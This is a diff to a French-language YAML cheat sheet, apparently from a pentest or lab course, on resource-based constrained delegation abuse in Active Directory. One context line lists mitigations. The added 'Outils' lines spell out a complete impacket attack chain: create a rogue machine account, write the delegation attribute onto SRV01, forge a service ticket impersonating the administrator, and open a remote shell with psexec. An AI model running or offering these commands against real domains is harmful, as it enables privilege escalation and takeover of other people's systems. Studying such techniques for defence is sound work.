@@ -82,5 +82,7 @@ sections:
       - "**Parade** : `MachineAccountQuota` à 0, audits sur les écritures d'attributs de délégation, et revue des droits `GenericWrite` / `GenericAll` remis aux comptes du service desk."
   - titre: Outils
     points:
-      - "`impacket-rbcd domaine/user -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -action write`."
-      - "`impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/PC-MALVEILLANT$ -hashes :<hash>` — puis `export KRB5CCNAME` et `impacket-psexec -k -no-pass`."
+
+      - "`impacket-addcomputer -dc-ip 10.0.0.10 -computer-name PC-MALVEILLANT$ -computer-pass 'MotDePasse1!' domaine.lab/utilisateur:motdepasse` — crée un compte machine (MAQ ≥ 1), ou PowerMad `New-MachineAccount -MachineAccount PC-MALVEILLANT`."
+      - "`impacket-rbcd -action write -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse` — `-action read` vérifie le `msDS-AllowedToActOnBehalfOfOtherIdentity`, `-action remove` efface."
+      - "`impacket-getST -spn cifs/srv01.domaine.lab -altservice ldap -impersonate administrateur -dc-ip 10.0.0.10 'domaine.lab/PC-MALVEILLANT$:MotDePasse1!'` (ou `-hashes :<hash>`) puis `export KRB5CCNAME=administrateur.ccache` et `impacket-psexec -k -no-pass domaine.lab/administrateur@srv01.domaine.lab`."
